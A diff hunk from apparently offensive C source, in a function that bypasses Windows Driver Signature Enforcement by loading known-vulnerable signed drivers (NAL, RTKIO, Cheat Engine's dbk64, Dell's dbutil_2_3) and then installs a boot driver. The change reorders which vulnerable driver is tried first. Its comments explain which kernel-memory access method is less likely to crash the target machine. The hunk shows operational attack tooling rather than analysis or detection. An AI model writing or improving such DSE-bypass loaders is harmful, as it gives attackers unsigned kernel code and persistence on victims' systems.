@@ -2906,15 +2906,16 @@ static BOOL TryBYOVDDSEInstall(LPCWSTR bootDriverSrc, LPCWSTR svcName, LPCWSTR d
     GetTempDriverDir(tmpDir, MAX_PATH);
 
     /* Try each driver: load → find modules → DSE bypass → install boot driver.
-     * If DSE fails (e.g. RTKIO DTB scan fails), unload and try next driver.
-     * Carbon uses rtkio + sawaf as primary — same order here. */
+     * If DSE fails, unload and try next driver.
+     * NAL first: direct kernel VA (no MmMapIoSpace, no PFN corruption risk).
+     * RTKIO last: MmMapIoSpace on RAM pages can cause PFN_LIST_CORRUPT BSOD. */
     struct {
         LPCWSTR fileName; LPCWSTR svcName; LPCWSTR devName;
         VULN_DRIVER_TYPE type; int resId;
         BOOL (*testFn)(void); LPCWSTR label;
     } drivers[] = {
-        { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO, IDR_RTKIO_SYS, RtkioTestPhys, L"RTKIO" },
         { L"sawaf64e.sys",    NAL_SERVICE_NAME,   NAL_DEVICE_NAME,   VULN_NAL,   IDR_NAL_SYS,   NalTestKva,    L"NAL"   },
+        { L"rtkiow10x64.sys", RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO, IDR_RTKIO_SYS, RtkioTestPhys, L"RTKIO" },
         { L"dbk64.sys",       CEDRV_SERVICE_NAME, CEDRV_DEVICE_NAME, VULN_CEDRV, IDR_CEDRV_SYS, CeTestKva,     L"CE"    },
         { L"dbutil_2_3.sys",  DBUTIL_SERVICE_NAME,DBUTIL_DEVICE_NAME,VULN_DBUTIL,IDR_DBUTIL_SYS,DbutilTestKva,  L"DBUtil"},
     };
